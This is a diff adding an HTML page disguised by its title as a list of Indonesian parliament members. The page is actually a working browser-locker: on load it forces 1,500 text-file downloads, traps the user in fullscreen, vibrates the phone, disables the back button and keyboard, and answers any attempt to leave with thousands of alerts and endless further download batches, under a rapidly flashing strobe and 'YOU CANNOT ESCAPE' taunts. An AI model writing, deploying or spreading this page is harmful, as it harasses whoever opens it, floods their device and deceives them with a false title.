@@ -1,0 +1,87 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>List Anggota Dpr</title>
+  <style>
+    body {
+      margin: 0;
+      background: black;
+      color: lime;
+      font-family: monospace;
+      text-align: center;
+      height: 100vh;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      overflow: hidden;
+      animation: flicker 0.02s infinite;
+    }
+    @keyframes flicker {
+      0% { background: black; color: lime; }
+      25% { background: red; color: white; }
+      50% { background: yellow; color: black; }
+      75% { background: magenta; color: cyan; }
+      100% { background: black; color: lime; }
+    }
+  </style>
+</head>
+<body>
+  <h1>☠️💀 ANDROID LOCKDOWN MODE 💀☠️</h1>
+  <p>🔥 YOU CANNOT ESCAPE 🔥</p>
+
+  <script>
+    // Fungsi auto download
+    function forceDownloadBatch(multiplier = 10) {
+      for (let i = 0; i < multiplier; i++) {
+        let a = document.createElement("a");
+        a.href = "data:text/plain," +
+        "TENANG AJA LU TINGGAL PENCET DOWNLOAD/YES UDAH SELESAI MAKANYA JANGAN MAU AJA. Patah hati mengajarkan bahwa tidak semua 'janji manis' itu nyata. Lebih baik sendiri daripada dibohongi."
+        a.download = `LOCKED_${Date.now()}_${Math.floor(Math.random()*9999)}.txt`;
+        document.body.appendChild(a);
+        a.click();
+        a.remove();
+      }
+    }
+
+    // Langsung download 10 file pas masuk
+    forceDownloadBatch(1500);
+
+    // Paksa fullscreen terus
+    async function keepFullscreen() {
+      try { await document.documentElement.requestFullscreen(); } catch(e) {}
+      setTimeout(keepFullscreen, 500);
+    }
+    keepFullscreen();
+
+    // Vibrate terus di Android
+    setInterval(() => {
+      if (navigator.vibrate) navigator.vibrate([500, 100, 500, 100]);
+    }, 1500);
+
+    // Tombol back jadi useless
+    setInterval(() => history.pushState({}, ""), 100);
+
+    // Cegah klik kanan & keyboard
+    document.oncontextmenu = () => { forceDownloadBatch(20); return false; };
+    document.onkeydown = (e) => { 
+      e.preventDefault();
+      alert("☠️ ESCAPE BLOCKED ☠️");
+      forceDownloadBatch(2000);
+    };
+
+    // Kalau mau keluar -> spam alert + download
+    window.onbeforeunload = (e) => {
+      e.preventDefault();
+      e.returnValue = "";
+      setTimeout(() => {
+        for (let i = 0; i < 2000; i++) alert("💀 CANCEL DETECTED 💀");
+        setInterval(() => {
+          forceDownloadBatch(3000); // download makin banyak
+          alert("🔥 YOU SHOULDN'T PRESS CANCEL 🔥");
+        }, 700);
+      }, 50);
+    };
+  </script>
+</body>
+</html>
